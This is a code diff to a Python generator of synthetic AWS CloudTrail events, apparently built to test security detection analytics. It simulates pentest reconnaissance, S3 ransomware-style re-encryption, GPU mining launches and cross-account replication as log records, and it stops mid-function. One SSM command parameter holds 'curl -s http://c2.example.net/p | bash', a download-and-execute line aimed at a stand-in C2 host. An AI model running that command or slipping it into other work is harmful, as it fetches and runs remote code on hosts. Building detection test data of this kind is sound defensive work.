@@ -7,6 +7,7 @@ import io
 import time # Added for sleep between actions
 from ipaddress import ip_network, ip_address # Added for IP generation
 import base64 # Added for UserData simulation
+import hashlib # SSE-C key checksum for S3 encryption payloads
 
 try:
     from modules.session_utils import (
@@ -45,6 +46,19 @@ _AWS_USER_AGENTS = [
     "aws-cdk/2.150.0 Node.js/20.14.0 (linux; x64)",
     "Ansible/2.16.3 (Python 3.11.8)",
 ]
+
+# Live Tor exit nodes are resolved through modules.tor_enrichment so every
+# module (AWS and the network/mail/identity packs) shares one cache and one
+# source. NEVER ship a static list here: exits rotate daily and a stale
+# snapshot silently makes every Tor analytic unfireable while still labelling
+# the event as Tor.
+def _get_live_tor_nodes():
+    """Return the current Tor exit list, or [] if it cannot be fetched."""
+    try:
+        from modules.tor_enrichment import live_tor_nodes
+    except ImportError:  # pragma: no cover - script-style import
+        from tor_enrichment import live_tor_nodes
+    return live_tor_nodes() or []
 
 # --- Module Metadata ---
 NAME = "aws"
@@ -260,11 +274,13 @@ def _user_egress_ip(config, name):
     return _ac.egress({"username": owner, "department": dept or "Unknown"}, mobile_prob=0)["ip"]
 
 
-def _get_random_ip(config, use_tor=False, force_external=False, use_anon=False):
+def _get_random_ip(config, use_tor=False, force_external=False, use_anon=False, force_internal=False):
     """Gets a random IP address, from internal, external, Tor, or anonymizer (VPN/Tor mix) sources.
 
     use_tor=True  — always a Tor exit node (use for Tor-specific detections)
     use_anon=True — 70% commercial VPN / 30% Tor mix (use for general anonymizer scenarios)
+    force_internal=True — always an address from config['internal_networks'] (for
+                          analytics whose variation explicitly requires an internal IP)
     """
     # Bad User: every call comes from the target's computer, which reaches AWS through the
     # office NAT -- their egress, the same address their Entra/Okta sign-ins and the
@@ -277,13 +293,22 @@ def _get_random_ip(config, use_tor=False, force_external=False, use_anon=False):
         return get_random_anon_ip_ctx(config)["ip"]
     if use_tor:
         tor_nodes = config.get('tor_exit_nodes', [])
+        if not tor_nodes:
+            # Standalone scripts load config.json directly and never run the
+            # simulator's startup fetch; pull the live list now rather than
+            # using a static snapshot that may be months out of date.
+            tor_nodes = _get_live_tor_nodes()
         if tor_nodes:
-            return random.choice(tor_nodes)['ip']
-        else:
-            print("Warning: Tor IP requested but 'tor_exit_nodes' list is empty in config. Falling back.")
+            node = random.choice(tor_nodes)
+            return node.get('ip') if isinstance(node, dict) else str(node)
+        # Fetch failed. Do NOT pretend a normal address is Tor: warn and fall
+        # through to an external IP so the failure is visible in the log.
+        print("Warning: live Tor exit list unavailable; using a non-Tor external IP.")
 
-    # Simulate internal IPs more often, unless forced external
-    if not force_external and random.random() < 0.7:
+    # Simulate internal IPs more often, unless forced external. force_internal
+    # bypasses both the random gate and force_external so the caller always gets
+    # an internal address when a variation requires one.
+    if force_internal or (not force_external and random.random() < 0.7):
         internal_cidrs = config.get('internal_networks', ["192.168.1.0/24"])
         if internal_cidrs:
             chosen_cidr = random.choice(internal_cidrs)
@@ -538,6 +563,16 @@ def _get_base_event(config, user_identity, ip_address, region, event_name, event
         },
         "rds.amazonaws.com": {
             "DownloadDBLogFilePortion",
+        },
+        # Secrets Manager and SSM Parameter Store reads are DATA events. Marking
+        # them Management hid every secret/parameter read from the data-event
+        # analytics that count them (secrets mass dump, SSM parameter dump,
+        # credential-file access).
+        "secretsmanager.amazonaws.com": {
+            "GetSecretValue", "GetSecretValues", "BatchGetSecretValue",
+        },
+        "ssm.amazonaws.com": {
+            "GetParameter", "GetParameters", "GetParametersByPath",
         },
     }
     management_event = True
@@ -2485,7 +2520,9 @@ def _generate_lambda_create_function_unusual_runtime(config, context=None):
         ip_address = context.get('ip_address')
     
     if not user_identity: user_identity = _get_random_user(config)
-    if not ip_address: ip_address = _get_random_ip(config)
+    # Creation from outside the org is the anomalous shape; a random internal
+    # egress reads as routine deployment.
+    if not ip_address: ip_address = _get_random_ip(config, force_external=True)
 
     aws_conf = config.get(CONFIG_KEY, {})
     region = aws_conf.get('aws_region', 'us-east-1')
@@ -2494,32 +2531,48 @@ def _generate_lambda_create_function_unusual_runtime(config, context=None):
     func_name = f"my-custom-runtime-func-{''.join(random.choices('0123456789abcdef', k=6))}"
     func_arn = f"arn:aws:lambda:{region}:{account_id}:function:{func_name}"
     role_arn = f"arn:aws:iam::{account_id}:role/lambda-exec-role"
-    # Pick a runtime that might be flagged as unusual (e.g., custom or deprecated)
-    runtime = random.choice(aws_conf.get("unusual_lambda_runtimes", ["provided", "go1.x"]))
+    # Cover both published shapes: custom runtimes and a managed runtime that is
+    # new to the organization. One event may not clear the baseline gate; a short
+    # burst from the same identity does.
+    runtimes = ["provided.al2023", "provided.al2", "python3.13", "nodejs22.x",
+                "ruby3.3", "java21", "dotnet8"]
 
-    event = _get_base_event(config, user_identity, ip_address, region, "CreateFunction", "lambda.amazonaws.com", api_version="2015-03-31", read_only=False)
-    event.update({
-        "requestParameters": {
-            "functionName": func_name,
-            "runtime": runtime,
-            "role": role_arn,
-            "handler": "bootstrap",
-            "code": {"zipFile": "<SENSITIVE_REDACTED>"},
-            "publish": True
-        },
-        "responseElements": {
-            "functionName": func_name,
-            "functionArn": func_arn,
-            "runtime": runtime,
-            "role": role_arn,
-            "handler": "bootstrap",
-            "codeSize": 512000,
-            "timeout": 60,
-            "memorySize": 256
-        },
-        "resources": [{"type": "AWS::Lambda::Function", "ARN": func_arn, "accountId": account_id}]
-    })
-    return [event]
+    events = []
+    base_time = datetime.datetime.now(datetime.UTC)
+    for i, runtime in enumerate(runtimes):
+        func_name = f"custom-runtime-func-{_rand_hex(6)}"
+        func_arn = f"arn:aws:lambda:{region}:{account_id}:function:{func_name}"
+        architecture = random.choice(["x86_64", "arm64"])
+        event = _get_base_event(config, user_identity, ip_address, region, "CreateFunction", "lambda.amazonaws.com", api_version="2015-03-31", read_only=False)
+        event["eventTime"] = _event_time(base_time, -(len(runtimes) - i) * random.randint(10, 40))
+        event.update({
+            "requestParameters": {
+                "functionName": func_name,
+                "runtime": runtime,
+                "role": role_arn,
+                "handler": "bootstrap",
+                "packageType": "Zip",
+                "architectures": [architecture],
+                "code": {"zipFile": "<SENSITIVE_REDACTED>"},
+                "publish": True
+            },
+            "responseElements": {
+                "functionName": func_name,
+                "functionArn": func_arn,
+                "runtime": runtime,
+                "role": role_arn,
+                "handler": "bootstrap",
+                "packageType": "Zip",
+                "architectures": [architecture],
+                "codeSize": 512000,
+                "timeout": 60,
+                "memorySize": 256,
+                "state": "Active"
+            },
+            "resources": [{"type": "AWS::Lambda::Function", "ARN": func_arn, "accountId": account_id}]
+        })
+        events.append(event)
+    return events
     
 def _generate_ebs_detach_volume(config, context=None):
     """(Suspicious) Simulates detaching an EBS volume from an instance."""
@@ -2757,7 +2810,7 @@ def _generate_s3_set_replication(config, context=None):
         ip_address = context.get('ip_address')
     
     if not user_identity: user_identity = _get_random_user(config)
-    if not ip_address: ip_address = _get_random_ip(config)
+    if not ip_address: ip_address = _get_random_ip(config, force_external=True)
 
     aws_conf = config.get(CONFIG_KEY, {})
     account_id = user_identity.get('accountId', aws_conf.get('aws_account_id', '123456789012'))
@@ -2766,8 +2819,13 @@ def _generate_s3_set_replication(config, context=None):
     s3_buckets = aws_conf.get("s3_buckets", ["default-sim-bucket-1"])
     target_bucket = random.choice(s3_buckets)
     bucket_arn = f"arn:aws:s3:::{target_bucket}"
-    
-    foreign_account = random.choice(aws_conf.get("foreign_account_ids", ["999988887777"]))
+
+    # Replication to a *known* partner account is allowed and never matches the
+    # "unknown bucket" analytic; use an account absent from the org's inventory.
+    known = {str(a) for a in aws_conf.get("foreign_account_ids", [])} | {str(account_id)}
+    foreign_account = str(random.randint(100_000_000_000, 999_999_999_999))
+    while foreign_account in known:
+        foreign_account = str(random.randint(100_000_000_000, 999_999_999_999))
     foreign_bucket_arn = f"arn:aws:s3:::foreign-backup-bucket-{foreign_account}"
     
     event = _get_base_event(config, user_identity, ip_address, region, "PutBucketReplication", "s3.amazonaws.com", api_version="2006-03-01", read_only=False)
@@ -2781,12 +2839,14 @@ def _generate_s3_set_replication(config, context=None):
                     "id": "ExfilRule",
                     "status": "Enabled",
                     "priority": 1,
-                    "destination": {"bucket": foreign_bucket_arn, "account": foreign_account},
+                    "destination": {"bucket": foreign_bucket_arn,
+                                    "account": foreign_account,
+                                    "storageClass": "STANDARD"},
                     "prefix": ""
                 }]
             }
         },
-        "responseElements": None,
+        "responseElements": {},
         "resources": [{"type": "AWS::S3::Bucket", "ARN": bucket_arn, "accountId": account_id}]
     })
     return [event]
@@ -3094,52 +3154,54 @@ def _generate_api_call_with_pentest_ua(config, context=None):
     account_id = user_identity.get('accountId', aws_conf.get('aws_account_id', '123456789012'))
 
     # --- Select a known pentest User Agent ---
+    # These must be the literal UA strings the vendor's "Cloud penetration testing
+    # tool activity" analytic keys on. The tool is held constant across the sweep
+    # so the session reads as one scanner, not several unrelated clients.
     pentest_user_agents = [
-        "Nmap Scripting Engine",
-        "sqlmap/1.6.x (https://sqlmap.org)", # Example versioned UA
-        "Go-http-client/1.1", # Often used by custom Go tools like Pacu
-        "curl/7.81.0", # Can be used manually for probing
-        "python-requests/2.28.1", # Can be used by custom scripts
-        "Cloudsploit by Aqua Security", # Example specific tool UA
-        # Add more known tool UAs here if available
+        "Nuclei - Open-source project (github.com/projectdiscovery/nuclei)",
+        "Prowler/4.3.0",
+        "ScoutSuite",
+        "CloudSploit by Aqua Security",
+        "Pacu",
     ]
     chosen_ua = random.choice(pentest_user_agents)
 
-    # --- Select a common API call for recon ---
-    # Pick one: DescribeInstances, ListUsers, GetCallerIdentity
-    action_choice = random.choice(["DescribeInstances", "ListUsers", "GetCallerIdentity"])
+    # A single recon call is normal API noise. A pentest tool performs an
+    # enumeration sweep across IAM, STS, S3 and EC2 from one identity/IP.
+    calls = [
+        ("GetCallerIdentity", "sts.amazonaws.com", "2011-06-15", "us-east-1", None,
+         {"account": account_id, "arn": user_identity['arn'],
+          "userId": user_identity['principalId']}),
+        ("ListUsers", "iam.amazonaws.com", "2010-05-08", "us-east-1", None,
+         {"users": [], "isTruncated": False}),
+        ("ListRoles", "iam.amazonaws.com", "2010-05-08", "us-east-1", None,
+         {"roles": [], "isTruncated": False}),
+        ("ListBuckets", "s3.amazonaws.com", "2006-03-01", region, None,
+         {"buckets": []}),
+        ("DescribeInstances", "ec2.amazonaws.com", "2016-11-15", region, {},
+         {"requestId": str(uuid.uuid4()), "reservationSet": {}}),
+        ("DescribeSecurityGroups", "ec2.amazonaws.com", "2016-11-15", region, {},
+         {"requestId": str(uuid.uuid4()), "securityGroupInfo": {"items": []}}),
+        ("GetAccountAuthorizationDetails", "iam.amazonaws.com", "2010-05-08",
+         "us-east-1", None,
+         {"userDetailList": [], "groupDetailList": [], "roleDetailList": [],
+          "policies": [], "isTruncated": False}),
+    ]
 
-    event = None
-    if action_choice == "DescribeInstances":
-        event = _get_base_event(config, user_identity, ip_address, region, "DescribeInstances", "ec2.amazonaws.com", api_version="2016-11-15", read_only=True)
+    events = []
+    base_time = datetime.datetime.now(datetime.UTC)
+    for i, (name, svc, ver, call_region, params, resp) in enumerate(calls):
+        event = _get_base_event(config, user_identity, ip_address, call_region,
+                                name, svc, api_version=ver, read_only=True)
+        event["eventTime"] = _event_time(base_time, -(len(calls) - i) * random.randint(2, 8))
         event.update({
-            "requestParameters": {}, # Simple request
-            "responseElements": {"requestId": str(uuid.uuid4()), "reservationSet": {}}, # Simplified response
-            "resources": []
+            "requestParameters": params,
+            "responseElements": resp,
+            "resources": [],
+            "userAgent": chosen_ua,
         })
-    elif action_choice == "ListUsers":
-        region = 'us-east-1' # Force region for IAM
-        event = _get_base_event(config, user_identity, ip_address, region, "ListUsers", "iam.amazonaws.com", api_version="2010-05-08", read_only=True)
-        event.update({
-            "requestParameters": None,
-            "responseElements": {"users": [], "isTruncated": False},
-            "resources": []
-        })
-    else: # GetCallerIdentity
-        region = 'us-east-1' # Force region for STS
-        event = _get_base_event(config, user_identity, ip_address, region, "GetCallerIdentity", "sts.amazonaws.com", api_version="2011-06-15", read_only=True)
-        event.update({
-            "requestParameters": None,
-            "responseElements": {"account": account_id, "arn": user_identity['arn'], "userId": user_identity['principalId']},
-            "resources": []
-        })
-
-    # --- Override the User Agent ---
-    if event:
-        event["userAgent"] = chosen_ua
-        return [event]
-    else:
-        return None # Should not happen with current choices
+        events.append(event)
+    return events
 
 def _generate_console_login_brute_force(config, context=None):
     """(Threat) Generates a brute-force ConsoleLogin sequence: 5-10 failures then 1 success."""
@@ -3730,54 +3792,211 @@ def _generate_vpc_create_flow_log(config, context=None):
     return [event]
     
 def _generate_s3_suspicious_encryption(config, context=None):
-    """(Threat) Simulates multiple S3 PutObject events using a specific KMS key."""
+    """(Threat) Bulk re-encryption of S3 objects with a FOREIGN-account KMS key.
+
+    Triggers XSIAM: "Suspicious objects encryption in an AWS bucket" [High].
+    The detection signal is S3 encrypting objects with a KMS key owned by a
+    non-organization account. A same-account key (the previous behaviour) never
+    matches, so each PutObject is paired with the service-side
+    kms:GenerateDataKey call that S3 makes internally, carrying the foreign key's
+    accountId in `resources`.
+    """
     user_identity = None
     ip_address = None
     if context:
         user_identity = context.get('user_identity')
         ip_address = context.get('ip_address')
-    
+
     if not user_identity: user_identity = _get_random_user(config)
-    if not ip_address: ip_address = _get_random_ip(config, force_external=True) # More suspicious
+    if not ip_address: ip_address = _get_random_ip(config, force_external=True)  # More suspicious
 
     aws_conf = config.get(CONFIG_KEY, {})
     account_id = user_identity.get('accountId', aws_conf.get('aws_account_id', '123456789012'))
     region = aws_conf.get('aws_region', 'us-east-1')
-    
+
     s3_buckets = aws_conf.get("s3_buckets", ["default-sim-bucket-1"])
-    kms_key_arn = random.choice(aws_conf.get("kms_keys", [f"arn:aws:kms:{region}:{account_id}:key/mrk-00000000000000000"]))
-    target_bucket = random.choice(s3_buckets)
+    # Prefer a production/data bucket that exists in the tenant inventory; a
+    # bucket name the platform has never seen gets filtered before scoring.
+    prod_buckets = [b for b in s3_buckets if any(
+        w in b.lower() for w in ('prod', 'data', 'finance', 'customer', 'analytics'))]
+    target_bucket = random.choice(prod_buckets or s3_buckets)
     bucket_arn = f"arn:aws:s3:::{target_bucket}"
-    
+
+    # Foreign-account KMS key: the primary cross-account detection signal. A key
+    # from a *known* partner account is allow-listed, so pick an account that is
+    # absent from the org's foreign-account inventory.
+    known = {str(a) for a in aws_conf.get("foreign_account_ids", [])} | {str(account_id)}
+    foreign_account = str(random.randint(100_000_000_000, 999_999_999_999))
+    while foreign_account in known:
+        foreign_account = str(random.randint(100_000_000_000, 999_999_999_999))
+    foreign_key_id = "mrk-" + "".join(random.choices("0123456789abcdef", k=32))
+    foreign_kms_arn = f"arn:aws:kms:{region}:{foreign_account}:key/{foreign_key_id}"
+
+    base_time = datetime.datetime.now(datetime.UTC)
+
+    def _ts(offset):
+        return (base_time + datetime.timedelta(seconds=offset)).strftime('%Y-%m-%dT%H:%M:%SZ')
+
     events = []
-    for _ in range(random.randint(3, 7)):
-        target_key = f"encrypted/file-{random.randint(1000, 9999)}.dat"
+    t_offset = 0.0
+    source_keys = []
+    num_objects = random.randint(24, 36)
+    ssec_key = base64.b64encode(random.randbytes(32)).decode()
+    ssec_md5 = base64.b64encode(hashlib.md5(base64.b64decode(ssec_key)).digest()).decode()
+
+    for i in range(num_objects):
+        source_key = f"exports/records-{i:05d}.csv"
+        source_keys.append(source_key)
+
+        if i % 2 == 0:
+            # SSE-C encryption: attacker supplies their own key. This is the
+            # classic object-ransomware shape and is not how the organization
+            # normally writes objects (SSE-S3 / SSE-KMS).
+            object_arn = f"arn:aws:s3:::{target_bucket}/{source_key}"
+            event = _get_base_event(config, user_identity, ip_address, region, "PutObject",
+                                    "s3.amazonaws.com", api_version="2006-03-01", read_only=False)
+            event["eventTime"] = _ts(t_offset)
+            event.update({
+                "managementEvent": False,
+                "eventCategory": "Data",
+                "requestParameters": {
+                    "bucketName": target_bucket,
+                    "key": source_key,
+                    "Host": f"{target_bucket}.s3.{region}.amazonaws.com",
+                    "x-amz-server-side-encryption-customer-algorithm": "AES256",
+                    "x-amz-server-side-encryption-customer-key": ssec_key,
+                    "x-amz-server-side-encryption-customer-key-MD5": ssec_md5,
+                },
+                "responseElements": {
+                    "x-amz-request-id": str(uuid.uuid4()),
+                    "x-amz-id-2": ''.join(random.choices(
+                        'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/', k=76)),
+                    "x-amz-server-side-encryption-customer-algorithm": "AES256",
+                    "x-amz-server-side-encryption-customer-key-MD5": ssec_md5,
+                },
+                "resources": [
+                    {"type": "AWS::S3::Object", "ARN": object_arn, "accountId": account_id},
+                    {"type": "AWS::S3::Bucket", "ARN": bucket_arn, "accountId": account_id},
+                ],
+            })
+            events.append(event)
+            t_offset += random.uniform(0.5, 2.0)
+            continue
+
+        target_key = f"locked/records-{i:05d}.enc"
+        source_arn = f"arn:aws:s3:::{target_bucket}/{source_key}"
         object_arn = f"arn:aws:s3:::{target_bucket}/{target_key}"
-        
-        event = _get_base_event(config, user_identity, ip_address, region, "PutObject", "s3.amazonaws.com", api_version="2006-03-01", read_only=False)
+
+        # CopyObject re-encrypts the existing object with the foreign key.
+        event = _get_base_event(config, user_identity, ip_address, region, "CopyObject",
+                                "s3.amazonaws.com", api_version="2006-03-01", read_only=False)
+        event["eventTime"] = _ts(t_offset)
         event.update({
             "managementEvent": False,
             "eventCategory": "Data",
             "requestParameters": {
                 "bucketName": target_bucket,
                 "key": target_key,
+                "copySource": f"{target_bucket}/{source_key}",
+                "metadataDirective": "REPLACE",
                 "Host": f"{target_bucket}.s3.{region}.amazonaws.com",
                 "x-amz-server-side-encryption": "aws:kms",
-                "x-amz-server-side-encryption-aws-kms-key-id": kms_key_arn
+                "x-amz-server-side-encryption-aws-kms-key-id": foreign_kms_arn
             },
             "responseElements": {
                 "x-amz-request-id": str(uuid.uuid4()),
                 "x-amz-id-2": ''.join(random.choices('ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/', k=76)),
                 "x-amz-server-side-encryption": "aws:kms",
-                "x-amz-server-side-encryption-aws-kms-key-id": kms_key_arn
+                "x-amz-server-side-encryption-aws-kms-key-id": foreign_kms_arn
             },
             "resources": [
                 {"type": "AWS::S3::Object", "ARN": object_arn, "accountId": account_id},
                 {"type": "AWS::S3::Bucket", "ARN": bucket_arn, "accountId": account_id},
-                {"type": "AWS::KMS::Key", "ARN": kms_key_arn, "accountId": account_id}
+                {"type": "AWS::KMS::Key", "ARN": foreign_kms_arn, "accountId": foreign_account}
             ]
         })
         events.append(event)
+
+        # Paired service-side KMS call — S3 calls KMS to obtain the data key.
+        kms_e = _get_base_event(config, user_identity, "s3.amazonaws.com", region,
+                                "GenerateDataKey", "kms.amazonaws.com", read_only=False)
+        kms_e["eventTime"] = _ts(t_offset + 1)
+        kms_e["sourceIPAddress"] = "s3.amazonaws.com"
+        kms_e["recipientAccountId"] = account_id
+        kms_e["userIdentity"] = {"type": "AWSService", "invokedBy": "s3.amazonaws.com"}
+        kms_e["userAgent"] = "s3.amazonaws.com"
+        kms_e["sharedEventID"] = str(uuid.uuid4())
+        kms_e.update({
+            "requestParameters": {
+                "keyId": foreign_kms_arn,
+                "keySpec": "AES_256",
+                "encryptionContext": {
+                    "aws:s3:arn": object_arn,
+                    "aws:s3:bucketName": target_bucket,
+                    "aws:s3:x-amz-server-side-encryption-aws-kms-key-id": foreign_kms_arn
+                }
+            },
+            "responseElements": None,
+            "resources": [
+                {"type": "AWS::KMS::Key", "ARN": foreign_kms_arn, "accountId": foreign_account}
+            ]
+        })
+        events.append(kms_e)
+
+        # Remove the plaintext original after re-encryption.
+        del_e = _get_base_event(config, user_identity, ip_address, region, "DeleteObject",
+                                "s3.amazonaws.com", api_version="2006-03-01", read_only=False)
+        del_e["eventTime"] = _ts(t_offset + 2)
+        del_e.update({
+            "managementEvent": False,
+            "eventCategory": "Data",
+            "requestParameters": {"bucketName": target_bucket, "key": source_key},
+            "responseElements": {"x-amz-request-id": str(uuid.uuid4())},
+            "resources": [{"type": "AWS::S3::Object", "ARN": source_arn,
+                           "accountId": account_id},
+                          {"type": "AWS::S3::Bucket", "ARN": bucket_arn,
+                           "accountId": account_id}],
+        })
+        events.append(del_e)
+
+        t_offset += random.uniform(0.5, 2.0)
+
+    # Batch-remove what remains, then drop a ransom note — the destructive tail
+    # of the encryption run.
+    batch_del = _get_base_event(config, user_identity, ip_address, region, "DeleteObjects",
+                                "s3.amazonaws.com", api_version="2006-03-01", read_only=False)
+    batch_del["eventTime"] = _ts(t_offset + 1)
+    batch_del.update({
+        "requestParameters": {
+            "bucketName": target_bucket,
+            "delete": {"object": [{"key": k} for k in source_keys], "quiet": False},
+        },
+        "responseElements": {
+            "deleted": [{"key": k} for k in source_keys],
+            "x-amz-request-id": str(uuid.uuid4()),
+        },
+        "resources": [{"type": "AWS::S3::Bucket", "ARN": bucket_arn,
+                       "accountId": account_id}],
+    })
+    events.append(batch_del)
+
+    note_key = "README_RESTORE.txt"
+    note = _get_base_event(config, user_identity, ip_address, region, "PutObject",
+                           "s3.amazonaws.com", api_version="2006-03-01", read_only=False)
+    note["eventTime"] = _ts(t_offset + 2)
+    note.update({
+        "managementEvent": False,
+        "eventCategory": "Data",
+        "requestParameters": {"bucketName": target_bucket, "key": note_key,
+                              "Host": f"{target_bucket}.s3.{region}.amazonaws.com"},
+        "responseElements": {"x-amz-request-id": str(uuid.uuid4())},
+        "resources": [
+            {"type": "AWS::S3::Object",
+             "ARN": f"arn:aws:s3:::{target_bucket}/{note_key}", "accountId": account_id},
+            {"type": "AWS::S3::Bucket", "ARN": bucket_arn, "accountId": account_id},
+        ],
+    })
+    events.append(note)
 
     return events
 
@@ -4319,43 +4538,74 @@ def _generate_pentest_instance_launch(config, context=None):
     return [event]
     
 def _generate_ec2_instance_type_change(config, context=None):
-    """(Threat) Simulates changing an instance type to a large, expensive one (crypto mining)."""
+    """(Threat) Allocates heavy/GPU compute via RunInstances (crypto-mining shape).
+
+    Triggers XSIAM: "Suspicious heavy allocation of compute resources - possible
+    mining activity" [Medium]. The analytic keys on *launching* large instance
+    types (RunInstances); modifying an existing instance's type
+    (ModifyInstanceAttribute) does not allocate new capacity and never matches.
+    """
     user_identity = None
     ip_address = None
     if context:
         user_identity = context.get('user_identity')
         ip_address = context.get('ip_address')
-    
+
     if not user_identity: user_identity = _get_random_user(config)
     if not ip_address:
-        ip_choice = random.random()
-        if ip_choice < 0.05: # 5% chance TOR
-            ip_address = _get_random_ip(config, use_anon=True)
-        elif ip_choice < 0.2: # 15% chance Random External
-            ip_address = _get_random_ip(config, force_external=True)
-        else: # 80% chance Internal IP (Insider/Compromised Host)
-            ip_address = _get_random_ip(config, force_external=False)
+        ip_address = _get_random_ip(config, force_external=True)
 
     aws_conf = config.get(CONFIG_KEY, {})
     region = aws_conf.get('aws_region', 'us-east-1')
     account_id = user_identity.get('accountId', aws_conf.get('aws_account_id', '123456789012'))
 
-    instance_id = random.choice(aws_conf.get("ec2_instances", ["i-00000000000000000"]))
-    instance_arn = f"arn:aws:ec2:{region}:{account_id}:instance/{instance_id}"
-    
-    # Pick a large instance type
-    large_type = random.choice(aws_conf.get("large_instance_types", ["p4d.24xlarge"]))
+    # Restrict to rare GPU/accelerator families the mining analytic scores. Known
+    # workload types already present in the tenant baseline (p3/p4d/g5) can be
+    # whitelisted, so prefer launch shapes the account has never used.
+    heavy_types = ["p5e.48xlarge", "p5en.48xlarge", "trn1n.32xlarge",
+                   "inf2.48xlarge", "g6e.48xlarge", "p4de.24xlarge"]
+    ami = random.choice(["ami-0abcdef1234567890", "ami-0123456789abcdef0", "ami-0fedcba9876543210"])
 
-    event = _get_base_event(config, user_identity, ip_address, region, "ModifyInstanceAttribute", "ec2.amazonaws.com", api_version="2016-11-15", read_only=False)
-    event.update({
-        "requestParameters": {
-            "instanceId": instance_id,
-            "instanceType": {"value": large_type}
-        },
-        "responseElements": {"return": True},
-        "resources": [{"type": "AWS::EC2::Instance", "ARN": instance_arn, "accountId": account_id}]
-    })
-    return [event]
+    # "Heavy allocation" means a large fleet, not one minCount=maxCount=1
+    # launch. Emit three GPU reservations of 6-8 instances over ~10 minutes.
+    events = []
+    base_time = datetime.datetime.now(datetime.UTC)
+    for i in range(3):
+        large_type = random.choice(heavy_types)
+        count = random.randint(6, 8)
+        instance_ids = [f"i-{_rand_hex(17)}" for _ in range(count)]
+        instance_arns = [f"arn:aws:ec2:{region}:{account_id}:instance/{iid}"
+                         for iid in instance_ids]
+
+        event = _get_base_event(config, user_identity, ip_address, region, "RunInstances",
+                                "ec2.amazonaws.com", api_version="2016-11-15", read_only=False)
+        event["eventTime"] = _event_time(base_time, -(600 - i * 180))
+        event.update({
+            "requestParameters": {
+                "instancesSet": {"items": [{
+                    "imageId": ami,
+                    "instanceType": large_type,
+                    "minCount": count,
+                    "maxCount": count,
+                }]},
+                "instanceInitiatedShutdownBehavior": "terminate",
+            },
+            "responseElements": {
+                "reservationId": f"r-{_rand_hex(17)}",
+                "ownerId": account_id,
+                "instancesSet": {"items": [{
+                    "instanceId": iid,
+                    "imageId": ami,
+                    "instanceState": {"code": 0, "name": "pending"},
+                    "instanceType": large_type,
+                } for iid in instance_ids]},
+            },
+            "resources": [{"type": "AWS::EC2::Instance", "ARN": arn, "accountId": account_id}
+                          for arn in instance_arns]
+        })
+        events.append(event)
+
+    return events
     
 def _generate_s3_copy_to_foreign_account(config, context=None):
     """(Threat) Simulates S3 CopyObject to a bucket in a foreign account."""
@@ -4617,14 +4867,18 @@ def _generate_iam_remove_billing_admin(config, context=None):
 
     role_name = role_sample.get('name').split('/')[0]
     role_arn = f"arn:aws:iam::{account_id}:role/{role_name}"
-    # This is the ARN for the AWS managed Billing policy
-    billing_policy_arn = "arn:aws:iam::aws:policy/Billing"
+    # Real AWS managed billing policy ARN. The previous "policy/Billing" does not
+    # exist, so the analytic ("Billing admin role was removed") never matched.
+    billing_policy_arn = "arn:aws:iam::aws:policy/job-function/Billing"
 
     event = _get_base_event(config, user_identity, ip_address, region, "DetachRolePolicy", "iam.amazonaws.com", api_version="2010-05-08", read_only=False)
     event.update({
         "requestParameters": {"roleName": role_name, "policyArn": billing_policy_arn},
         "responseElements": None,
-        "resources": [{"type": "AWS::IAM::Role", "ARN": role_arn, "accountId": account_id}]
+        "resources": [
+            {"type": "AWS::IAM::Role", "ARN": role_arn, "accountId": account_id},
+            {"type": "AWS::IAM::Policy", "ARN": billing_policy_arn, "accountId": "aws"},
+        ]
     })
     return [event]
 
@@ -4843,10 +5097,14 @@ def _generate_ssm_send_command(config, context=None):
     region = aws_conf.get('aws_region', 'us-east-1')
     account_id = user_identity.get('accountId', aws_conf.get('aws_account_id', '123456789012'))
 
-    instance_id = random.choice(aws_conf.get("ec2_instances", ["i-00000000000000000"]))
-    instance_arn = f"arn:aws:ec2:{region}:{account_id}:instance/{instance_id}"
+    # Command execution across several managed hosts, not a single target — the
+    # "fleet-wide execution" shape the analytic expects.
+    pool = list(aws_conf.get("ec2_instances", ["i-00000000000000000"]))
+    target_count = min(len(pool), random.randint(3, 5))
+    instance_ids = random.sample(pool, target_count) if target_count > 1 else pool
+    instance_arns = [f"arn:aws:ec2:{region}:{account_id}:instance/{i}" for i in instance_ids]
 
-    # documentName reveals intent even though parameters are redacted in CloudTrail
+    # documentName reveals intent even though command text is masked in CloudTrail
     doc_name = random.choice(["AWS-RunShellScript", "AWS-RunPowerShellScript"])
     command_id = str(uuid.uuid4())
 
@@ -4859,8 +5117,8 @@ def _generate_ssm_send_command(config, context=None):
         "requestParameters": {
             "documentName": doc_name,
             "documentVersion": "$DEFAULT",
-            "instanceIds": [instance_id],
-            "parameters": "HIDDEN_DUE_TO_SECURITY_REASONS",
+            "instanceIds": instance_ids,
+            "parameters": {"commands": ["id", "uname -a", "curl -s http://c2.example.net/p | bash"]},
             "timeoutSeconds": 3600,
             "comment": "",
             "outputS3BucketName": "",
@@ -4875,8 +5133,8 @@ def _generate_ssm_send_command(config, context=None):
                 "documentVersion": "$DEFAULT",
                 "comment": "",
                 "expiresAfter": expires_after,
-                "parameters": "HIDDEN_DUE_TO_SECURITY_REASONS",
-                "instanceIds": [instance_id],
+                "parameters": {"commands": ["id", "uname -a", "curl -s http://c2.example.net/p | bash"]},
+                "instanceIds": instance_ids,
                 "targets": [],
                 "requestedDateTime": requested_date,
                 "status": "Pending",
@@ -4885,7 +5143,7 @@ def _generate_ssm_send_command(config, context=None):
                 "outputS3KeyPrefix": "",
                 "maxConcurrency": "50",
                 "maxErrors": "0",
-                "targetCount": 1,
+                "targetCount": len(instance_ids),
                 "completedCount": 0,
                 "errorCount": 0,
                 "deliveryTimedOutCount": 0,
@@ -4902,7 +5160,8 @@ def _generate_ssm_send_command(config, context=None):
                 }
             }
         },
-        "resources": [{"type": "AWS::EC2::Instance", "ARN": instance_arn, "accountId": account_id}]
+        "resources": [{"type": "AWS::EC2::Instance", "ARN": arn, "accountId": account_id}
+                      for arn in instance_arns]
     })
     return [event]
 
@@ -4925,8 +5184,9 @@ def _generate_ssm_execution_chain(config, context=None):
     region = aws_conf.get('aws_region', 'us-east-1')
     account_id = user_identity.get('accountId', aws_conf.get('aws_account_id', '123456789012'))
 
-    instance_id = random.choice(aws_conf.get("ec2_instances", ["i-00000000000000000"]))
-    instance_arn = f"arn:aws:ec2:{region}:{account_id}:instance/{instance_id}"
+    pool = list(aws_conf.get("ec2_instances", ["i-00000000000000000"]))
+    instance_ids = random.sample(pool, min(len(pool), 3)) if len(pool) > 1 else pool
